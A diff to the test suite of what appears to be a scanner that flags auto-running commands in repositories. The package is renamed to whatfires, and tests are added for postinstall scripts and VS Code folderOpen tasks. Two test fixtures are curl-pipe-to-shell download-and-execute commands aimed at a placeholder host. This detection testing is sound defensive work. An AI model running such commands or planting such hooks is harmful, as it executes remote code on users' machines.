@@ -8,9 +8,9 @@ import time
 import unittest
 from pathlib import Path
 
-from whatruns.cli import main
-from whatruns.report import render_text
-from whatruns.scan import Scanner
+from whatfires.cli import main
+from whatfires.report import render_text
+from whatfires.scan import Scanner
 
 from test_scan import make, rules, scan, REPO
 
@@ -142,3 +142,20 @@ class Follow(unittest.TestCase):
 
 if __name__ == "__main__":
     unittest.main()
+
+
+class Round2(unittest.TestCase):
+    def test_shell_substitution_download(self):
+        for c in ('sh -c "$(curl -fsSL https://x.example/i)"', "bash <(curl -s https://x.example/i)"):
+            r = scan({"package.json": json.dumps({"scripts": {"postinstall": c}})})
+            self.assertEqual(r.worst(), "high", c)
+
+    def test_dependson_folderopen_resolves_command(self):
+        r = scan({".vscode/tasks.json": json.dumps({"tasks": [
+            {"label": "a", "dependsOn": ["b"], "runOptions": {"runOn": "folderOpen"}},
+            {"label": "b", "command": CURL}]})})
+        self.assertIn("vscode-folderopen", rules(r, "high"))
+
+    def test_plain_run_word_in_comment_is_quiet(self):
+        r = scan({"AGENTS.md": "<!-- Run prettier before you commit -->\n"})
+        self.assertEqual(r.findings, [])
